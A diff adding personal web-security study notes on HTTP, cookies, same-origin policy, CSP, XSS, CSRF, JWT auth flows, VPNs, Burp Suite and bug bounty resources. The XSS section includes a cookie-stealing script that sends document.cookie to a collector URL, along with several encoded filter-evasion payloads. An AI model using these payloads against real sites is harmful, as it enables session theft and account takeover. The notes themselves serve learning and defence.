@@ -1,0 +1,547 @@
+SECURITY
+==========================
+
+TODO
+  X Frame headers
+  Referrer-Policy  
+
+
+
+--- http
+
+  http headers
+    formula
+      VERB /resource/locator HTTP/1.1
+      Header1: Value1
+      Header2: Value2
+      2 crlf sequences (to separate header from body)
+      Body
+
+    headers:
+      Host          - which host handles the request
+      Accept        - which MIME type is accepted by client (often json or xml)
+      Cookie        - enables passing cookie data to server
+      Referrer      - which page led to that request
+      Authorization - used for auth pages
+        different variants:
+          - ntlm
+	  - Basic (common) (no encryption - has base64 blob username password !!!can use with decoder)	
+
+
+
+--- cookies, sessions
+
+  cookie
+    - key value pairs stored on a client for a fixed period
+    - set via server response header (or by JS - document.cookie)
+    - sent with each request to the domain they are scoped for
+    - has domain pattern (sometimes very specific, sometimes root domain that applies to subdomains)
+      !! setting cookies for domains might be a security flaw
+      
+    e.g.
+      res.setHeader("Set-Cookie", "something=true; expires=<httpdateformat>; Max-Age=10"; Secure; HttpOnly)
+
+    !! cookie can be deleted by updating its expiration time to zero
+    !! more cookies = larger server requests (store client-only stuff in web storage)
+
+    attributes (flags)
+      Secure - set https only
+      HttpOnly
+        - inaccessible to the JS document.cookie API (XSS prevention)
+        - sent to the server, useful for server side session
+        
+      Domain - which server can receive a cookie (domain + subdomains) e.g. domain=example.com
+      Path - server path that must exist for cookie header to be sent (+ subdirectories) e.g. path=/blog"
+      
+      Expires - delete from browser after this date e.g. expires=Thu, 18 Dec 2025 12:00:00 UTC
+      MaxAge - delete the cookie after these seconds e.g. max-age=31536000
+      SameSite - when cookie is sent on cross-origin requests (Strict, Lax, None) e.g. SameSite=Lax;
+    
+    TODO
+    scoping rules: //
+      - added for domain can be read by any subdomain e.g. example.com + all subdomains
+      - added for subdomain can be read by it and its subdomains
+      
+      - subdomain (test.example.com) 
+        can set cookies for
+	  - its own subdomains (foo.test.example.com)
+	  - its parent (example.com)
+	can't
+	  - its siblings (test2.example.com)
+
+      !! often scoping is lousy, insecure code may access cookies of subdomains or parent domain
+
+  session
+    - stored on server (db often)
+    - not in request, not in code variable in app
+
+    - works in combination with cookie (with hashed id of session)
+    e.g.
+      1 client -> server - req POST login send credentials
+      2 server           - store user in session in server memory
+      3 server -> client - send session id cookie
+      4 client -> server - send req with session id cookie
+      5 server           - get user from session based on id > verify it > respond
+
+    - useful for shared data across requests (authentication, card)
+
+    e.g.
+      https://github.com/expressjs/session
+	
+      req.session.save(err => req.redirect('/')) - to be sure that after session created, often with redirects
+      req.session.destroy() - destroys session data e.g. logout, cookie stays but is invalid (deleted on browser close, renewed on login)
+
+
+
+--- same origin policy SOP
+
+  prevents making requests across separate domains
+    - what domains u can contact via XMLHttpRequest
+    - restricts DOM access across separate windows
+	
+  TODO
+  same origin - urls protocol, port, host are the same
+  origin matching 
+    - more strict than cookies
+    - protocols must match e.g. http/http	
+    - domain names must match exactly (no subdomains, wildcards)	
+    - ports must match
+
+  might be loosened
+    - document.domain (change in js, which subd u can communicate with)
+    - postMessage
+      - anyone can call them into an iframe
+      - chrome extensions often use postMessage to move around to go out of their sandbox - often vulnarable to XSS)
+    - CORS
+    !! try not to, improve design
+
+  cross origin resource sharing CORS
+    - allows make XMLHttpRequest from outside of origin (webgl can read textures across domains)	
+    !! may pass receiving domains cookies // TODO
+
+  iframe
+    .contentDocument - iframe and parent same-origin ? document (iframe's?) : null
+
+
+
+--- CSP Content Security Policy, subresource intergrity
+
+  subresource intergrity 
+    - https://www.youtube.com/watch?v=5a3LthQ2xCI
+
+    1 add integrity attribute to script tag
+    2 add hashed value of the file content into it
+    3 add script-src with all scripts hash values into meta http-equiv="Content-Security-Policy"
+
+  CSP
+    - describes where site can go to download stuff (fights XSS), where forms can be submitted, etc (name trusted sources, disable inline resources)
+    - https://www.youtube.com/watch?v=1-sx4AmjGCI&t=0s
+
+    - add CSP meta tag to head tag
+    e.g. <meta http-equiv="Content-Security-Policy" content="default-src 'self'; img-src https://*; child-src 'none';">
+    e.g. https://gist.github.com/prof3ssorSt3v3/a28a0b105225954b0505b231128c5b84
+    e.g. <meta http-equiv="Content-Security-Policy" content="frame-src http:localhost" />
+
+
+
+--- vulnerabilities
+
+  XSS
+    - attack on the website by injecting script into it
+
+    vulns:
+      - steal cookies
+      - modify site appearance or behaviour
+      - force user to make an action
+      - redirect to phishing
+  
+    prevention
+      - HttpOnly cookie attribute
+      - CSP
+      - encode (html entities) untrusted variables printed to page e.g. PHP htmlentities()
+      - sanitize "javascript:" from URIs (also with capital J)
+      - outbound sanitizing (when getting from server/db)
+
+      https://owasp.org/www-community/xss-filter-evasion-cheatsheet
+      https://www.owasp.org/index.php/XSS_(Cross_Site_Scripting)_Prevention_Cheat_Sheet
+      https://www.owasp.org/index.php/XSS_Filter_Evasion_Cheat_Sheet
+
+    non-persistent (reflected XSS) script
+      - only affects users running the site
+      - may indicate unprotected input fields
+      - harnessed by attaching the script to the URL/link (hiding is possible)
+
+    persistent-script
+      - persists on a website usually by being stored in a database
+      - may be stored somewhere else and be linked to with script src e.g. <script>window.location="http://localhost/xss/cookiemonster.php?cookie="+escape(document.cookie)</script>
+
+    bypassing filters:
+      - old times PHP magic_quotes_bpc, 
+      - String.fromCharCode(88,83,83) - string generated on runtime on person's computer not server
+      - hex encoding e.g. <a href=&#x6A;&#x61;&#x76;&#x61;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3A;&#x61;&#x6C;&#x65;&#x72;&#x74;&#x28;&#x27;&#x58;&#x53;&#x53;&#x27;&#x29;>Click Me!</a>
+      - ascii encoded 
+        - good for bypassing word blacklists and quote filters
+        e.g. <a href=&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#39;&#88;&#83;&#83;&#39;&#41;>Click Me!</a>
+      - url encoded e.g. %3Cscript%3Ealert%28%27xss%27%29%3C%2Fscript%3E
+      - full hex encoded e.g. %3c%73%63%72%69%70%74%3e%61%6c%65%72%74%28%27%78%73%73%27%29%3c%2f%73%63%72%69%70%74%3e
+      - base64 encode...
+
+  html parsing vulns
+    - parsing in different specs (e.g. HTML5) might introduce vulns
+    - html is also parsed by WAFWs
+
+    - browser and WAFW parse differently? possibly vulns can make it
+      e.g. <script/xss ... - browser whitespaces 'script xss', WAFW may let it trough as a different element)
+    - legacy parsing <script> may auto add closing tag, may auto add closing signs
+
+  content sniffing vulns
+    - send data to browser with not enough data - browser fills it in by sniffing the content and guessing
+
+    MIME
+      - less common nowadays 
+      - browser treats accordingly file by guesing its content (IE6/7) 
+	
+    Encoding
+      - mainly older browsers
+      !! may pass filters, e.g. impersonate UTF-7 to be parsed as such and pass with unsafe chars
+
+    prevention
+      - specify encoding and MIME types
+
+
+  TODO all bellow vvv
+  iframe (cookie path) + contentDocument.cookie = bypass cookie path
+    prevention
+      - use different domain/subdomain (CORS)
+
+  rXSS - Reflected XSS attack
+    - user input with no sanitization or encoding is reflected back to user e.g. php form data used in html
+    - allows hacker to run any JS on user's browser (having same access as user)
+
+  cross site request forgery CSRF
+    - https://portswigger.net/web-security/csrf
+    prevention
+      SameSite cookie (some)
+      TODO
+      - user can use session in your app only views (request with token)
+      - csrf token
+        - random hashed val (cant be guessed)
+        - server determines if it is valid (cant be guessed)
+        - new token for every rendered page (token cant be stolen)
+      TODO
+      csrf token
+        unique token generated for EACH FORM (hopefully) (lasts few minutes) that has to be sent with req to know that user from correct view/ sent it
+
+        cors same origin policy also solves but csrf token needed to protect from simple requests which don't trigger CORS preflight
+
+        1 client login -> 
+        2 <- server send CSRF token (stored in cookies or session store (maybe more options))
+        3 client sends it with subsequent form submissions (post, put, delete) with headers e.g. "CSRF-Token": "Z5HUfRLy-har6LnBRYKNYSFeJKDvCkUwAgdI"
+        4 server validates received token if validates according to secret
+
+        NOT SAME CLIENT? token invalid
+	
+        RECOMMENDED FOR
+          all requests of normal user processed by browser (no browser client not needed)
+          permanent actions - auth, delete account, create account, posting a comment
+	
+    - very common, often system wide, often high value problem
+  
+    1 attacker tricks victim to going into some page 
+    2 which then submits data to target site as victim
+
+    TODO
+    e.g. 
+      when server gets a post req with some user data how does it know that it came from the real site?:
+	- Referrer header in HTTP req - unreliable and might be forged
+        - !! use CSRF tokens
+	  1 generate a random token
+	  2 tie it with user session
+	  3 embed it in each form u generate
+	  4 form sends hidden input (CSRF token)
+	  5 server getting any POST req should always check:
+	    - that CSRF token is present
+	    - and matches the token associated with user session
+	  !! only POST should change data/state
+	     this solution won't work with GET changing state (!!!GET should only get data)
+	  !! apps often change state with GET - vuln
+
+        TODO
+	dynamic CSRF-proof forms 
+	  !! bad solution as u give away CSRF token
+	  instead of every form having CSRF token baked in on the server which:
+	    - needs token to be put into the form
+	    - needs these pages generated a new every time on the server
+	    - can't cache them (except per user) as they have user specific token
+	  they load a file from server e.g. /csrf.js
+	    - which add a var (CSRF token) on page or its scope
+	    - then walk through all forms in page and add the CSRF token
+	    !! CSRF token sits in JS and what stops attacker from adding it to the exploit?	
+
+    TODO
+    unique token generated for EACH FORM (hopfully) (lasts few minutes) that has to be sent with req to know that user from correct view/ sent it
+    cors same origin policy also solves but csrf token needed to protect from simple requests which don't trigger CORS preflight
+ 
+    1 client login -> 
+    2 <- server send CSRF token (stored in cookies or session store (maybe more options))
+    3 client sends it with subsequent form submissions (post, put, delete)
+	with headers i.e. "CSRF-Token": "Z5HUfRLy-har6LnBRYKNYSFeJKDvCkUwAgdI"
+    4 server validates received token if validates according to secret
+
+    NOT SAME CLIENT? token invalid
+    RECOMMENDED FOR all requests of normal user processed by browser (no browser client not needed)
+	permanent actions - auth, delete account, create account, posting a comment
+
+  SQL injection
+    prevention
+      inbound sanitizing (before putting data to db)
+    
+  remote file inclusion  
+    prevention
+      inbound sanitizing //
+
+
+
+--- web application firewalls WAFW
+  
+  https://www.cloudflare.com/learning/ddos/glossary/web-application-firewall-waf/
+  - parses html
+
+
+
+--- jwt
+
+  TODO
+  - encoded token (being transfered between server-client)
+    header (type and encoding algo)
+    payload data (our stored info)
+    verify signature (allows verify that client didn't change token)
+    !! encodes data and header with your secret key
+		
+  - good as all data needed for auth is stored inside it 
+  - good for microservices (no need access sync dbs/)
+
+  1 client -> server - req POST login send credentials
+  2 server           - create JWT token with secret for user
+  3 server -> client - send JWT to client
+  4 client           - stores JWT (i.e. in cookies, app state, browser storage)
+  5 client -> server - send req with JWT (often in header - Authorization: Bearer <token>)
+  6 server           - verify JWT signature, get user from JWT,	respond
+  
+  security compromises
+    browser storage 
+      - accessible from JS XSS prone (escaping helps, but third party code CNSs are vuln, also easy to miss some escape protection)
+      https is highly recommended for sencindg JWTs as no secure standards are enforced by web storage
+      https://dev.to/rdegges/please-stop-using-local-storage-1i04
+    cookies 
+      - HttpOnly can't be read by JS (so have to be read differently and not through Authorization header of req)
+      HttpOnly and Secure flags are recommended, SameSite flag might help against CSRF if possible to use it
+      nice https://medium.com/@ryanchenkie_40935/react-authentication-how-to-store-jwt-in-a-cookie-346519310e81
+    app state - no session memory (unless persisted but then stored on server as in older non jwt sessions)
+
+    https://dev.to/cotter/localstorage-vs-cookies-all-you-need-to-know-about-storing-jwt-tokens-securely-in-the-front-end-15id
+			
+
+    - have revocation list of compromised tokens so that u wouldn't need to change secret for all
+    - tls - MITM attacks are dangerous, stoled JWT would need revocation quickly
+
+  ---
+  
+  auth server (get tokens) separate from resource server 
+
+  1 app loads / reopen browser
+    + - get /csrf-token set to default post headers
+    + try autorefresh, if fail redirect to login
+      - handle expired refresh token error
+
+  2 user login
+    + - get /csrf-token set to default post headers
+    + - return access token set to memory
+    + set refresh token cookie (encrypted) (store reftoken to db associated with a user)
+    + return access token expiry and init a countdown for autorefresh token
+	
+  3 logout
+    + delete access token from client
+    - [add access token to revoked list]
+    + get csrf?
+    + add syncLogout logic from https://hasura.io/blog/best-practices-of-using-jwt-with-graphql/#silent_refresh
+    - [invalidate refresh tokens too? to force logout/]
+    + delete refresh token/s
+
+  autorefresh
+    + call post /refresh-token
+    + get it from cookie, verify against db, generate new ref token and jwt and do as in login
+
+  ! send refresh token only with needed request
+
+  csrf
+    1 on app init get and set to axios default
+      const { data } = await axios.get('/csrf-token');
+      axios.defaults.headers.post['X-CSRF-Token'] = data.csrfToken;
+    2 on login get and set new one
+	
+  options:	
+
+    - jwt
+      1 /login req
+	set refresh token cookie
+	return 
+	  access token - store to memory
+	  jwt_token_expiry - start countwod to auto refresh on token expiry
+
+        on login get and set to axios default
+	  const { data } = await axios.get(`/jwt`);
+	  setJwt(data.token);
+
+	csurf cookies ?
+		
+	logout - delete token on client (enough? though others will use) vs invalidate on server //
+	
+	https://hasura.io/blog/best-practices-of-using-jwt-with-graphql/#silent_refresh
+
+
+
+--- VPN
+  
+  - may be 2 things:
+    1 service using VPN Tunnelling protocol to redirect traffic through a Remote VPN Server 
+      - VPN server + VPN software (remote tunneling protocol)
+    2 tool to extend private network over public connection (internet) e.g. to access company intranet from home
+ 
+  VPN service
+		  
+    1 u connect to VPN server (VPN app uses a tunneling protocol to create encrypted connection to it)
+    2 DNS query is resolved by the VPN and not ISP
+    3 VPN establishes connection between VPN server and website server
+  
+    traffic: you > VPN server > website > VPN server > you
+		
+    - Website don't know - your IP, location
+    - ISP don't know - your IP (only of VPN server)
+
+    !! also data is encrypted in case of interception (though TLS/SSL also does so, but not torrents, regular http etc)
+
+
+    [without]
+      1 browser contacts DNS server (assigned by ISP int. serv. provider) it gives back IP of website e.g. amazon.com
+      2 your device makes request to retrieve the site
+      3 ISP routes your request to the site server.. returns response
+
+      - Website knows - your ip, location
+      - ISP knows - what you want to visit by sending domain name to DNS and what you are looking in the site with further communication
+
+    VPN client
+      - which VPN server to connect
+      - which tunneling protocol to use
+      - which features to activate
+
+    VPN vulns
+      - if use outdated protocols i.e. PPTP
+      - insecure VPN service can let hacker impersonate VPN server intercepting data
+      - if VPN server is down it's off (some offer kill switch to disable ur connection if they are down)
+      - VPN provider may sell you data (especially mobile, Chinese owned) !!!no-logs VPN is important
+
+    VPN won't save against:
+      - Google, Facebook logins
+      - browser based tracking (cookies fingerprinting scripts) !! use addons that block tracking scripts e.g. NoScript, uBlock Origin, Ghostery
+      - payments with your name on the card
+
+  Alternatives
+
+    Tor
+      +
+	anonimity                        - directs traffic through network of volunteer nodes
+	encrypted traffic                - no one can view it along the way
+	difficult to track your activity - to reach site connections jumps several of these nodes (relays/servers)
+      -
+	slower                  - going through nodes..
+	potential security risk	- compromised exit nodes could be used to intercept traffic (if many such nodes anonimity might be broken)
+			
+    Proxy services
+      +
+	hides location - connects u to internet through intermediate server
+      -
+	no encryption usually
+	works on app level - if setup on browser or torrent client will only work there
+
+    VPN browsers
+      +
+        integrate VPN functionality in a browser
+      -
+        only for browser traffic
+
+  dedicated IP (Static IP)
+    - each time connect to VPN server u get a different Dynamic IP (shared by many)
+    - some things need ur ip to stay the same, some VPN providers offer Dedicated IP for $
+
+  DNS leak protection
+    - traffic ges through VPN but ISP still resolves DNS queries (mostly Windows problem)
+
+  kill switch
+    - if disconnected from VPN ur device tries reconnecting via regular connection
+      = ISP know where u are, Website knows ur IP
+    - Kill Switch kills ur internet if VPN drops
+
+  military-garde encryption - usually AES-256
+
+  multi-hop (double VPN)
+    - lets connect through 2+= VPN servers
+    - more secure, less performant
+
+  no log policy
+    - promise to not store data
+    - 3rd party audits often most reliable indicator
+
+  split tunneling - specifying websites to bypass the encrypted tunnel and connect directly (i.e. bank) 
+
+  shadowsocks
+    - open-source encryption protocol project for proxies
+    - disguises ur traffic to seem like regular HTTPS exchange
+    - harder to detect and block (!Great Firewall) than looking for OpenVPN usage signs
+
+  stealth mode (obfuscated servers)
+    - similar to shadowsocks
+    - used to scrabble regular VPN traffic
+    - difficult to detect even by advanced methods like DPI Deep Packet Inspection
+
+
+
+--- BURP
+
+  - most time spent in proxy history and repeater
+
+  Target /
+    - site map
+    - often used to set scope
+    - grey means that spider found refs for page but no req hit it (erroneus link? functionality that did not run yet?)
+  Spider - can find useful pages and functionality
+  Scanner - in PRO
+  Intruder - perform large number of reqs for auto testing (send reqs to here, edit something and get some data e.g. login req_
+  Repeater - used to repeat existing reqs and manipulate them to test for multitude of bugs (CTRL+U encodes characters e.g. query string)
+  Sequencer - capture tokens and assess them for flaws
+  Decorator - decode/encode data - base64 hex etc
+  Comparer - compare two types of data
+
+
+
+--- bug bounty guide
+
+  - Guide to learn hacking https://www.youtube.com/watch?v=2TofunAI6fU
+  - Finding your first bug https://portswigger.net/blog/finding-your-first-bug-bounty-hunting-tips-from-the-burp-suite-community
+  - Port Swigger Web Security Academy https://portswigger.net/web-security/learning-path
+  - Nahamsec's Twitch https://www.twitch.tv/nahamsec
+  - Nahamsec interviews with top bug bounty hunters https://www.youtube.com/c/Nahamsec
+  - Nahamsec's beginner repo https://github.com/nahamsec/Resources-for-Beginner-Bug-Bounty-Hunters
+  - Stök https://www.youtube.com/c/STOKfredrik
+  - InsiderPhD https://www.youtube.com/c/InsiderPhD
+  - Series for new bug hunters https://www.youtube.com/playlist?list=PLbyncTkpno5FAC0DJYuJrEqHSMdudEffw
+  - Jhaddix https://www.youtube.com/c/jhaddix
+  - Posts from Hacker101 members on how to get started hacking
+  - zonduu https://medium.com/@zonduu/bug-bounty-beginners-guide-683e9d567b9f
+  - p4nda https://enfinlay.github.io/bugbounty/2020/08/15/so-you-wanna-hack.html
+  - also a blog on subdomain takeovers https://enfinlay.github.io/sto/ip/domain/bugbounty/2020/09/12/ip-server-domain.html
+  - clos2100 on getting started without a technical background https://twitter.com/pirateducky/status/1300566000665014275
+  - al-madjus from 0 to bug hunter https://klarsen.net/uncategorized/from-0-to-bug-hunter-my-journey/
+  - dee-see's resources for Android Hacking https://blog.deesee.xyz/android/security/2020/01/13/android-application-hacking-resources.html
+  - hacker101 videos https://www.hacker101.com/videos
+
